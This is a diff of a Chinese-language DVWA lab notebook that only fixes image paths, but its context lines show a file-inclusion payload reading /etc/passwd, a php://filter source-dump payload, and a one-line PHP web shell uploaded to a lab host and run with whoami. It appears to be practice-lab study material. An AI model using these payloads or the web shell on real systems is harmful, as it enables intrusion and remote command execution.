@@ -5,14 +5,14 @@
 ### 1.1 文件包含（File Inclusion）
 - **任意文件读取**：修改 URL 参数`?page=/etc/passwd`，成功读取系统用户文件
 - **伪协议读源码**：使用`?page=php://filter/read=convert.base64-encode/resource=index.php`，将网页源码 Base64 编码后打印出来，解码后成功获取后端代码逻辑
-![File-Inclusion1](01-实战笔记/DVWA-WebShell/images/File-Inclusion1.png)
-![File-Inclusion2](images/File-Inclusion2.png)
+![File-Inclusion1](File-Inclusion1.png)
+![File-Inclusion2](File-Inclusion2.png)
 
 ### 1.2 文件上传（File Upload）
 - **制作木马**：在本地新建`shell.php`，内容为`<?php system($_GET['cmd']);?>`
 - **上传文件**：在网页上传该文件，回显路径为`../../hackable/uploads/shell.php`
 - **命令执行**：浏览器访问`http://192.168.184.129/hackable/uploads/shell.php?cmd=whoami`，成功回显`www-data`。实现任意系统命令执行（RCE）
-![File-Upload1](images/File-Upload1.png)![File-Upload2](images/File-Inclusion2.png)
+![File-Upload1](File-Upload1.png)![File-Upload2](File-Inclusion2.png)
 
 
 ## 2、漏洞原理
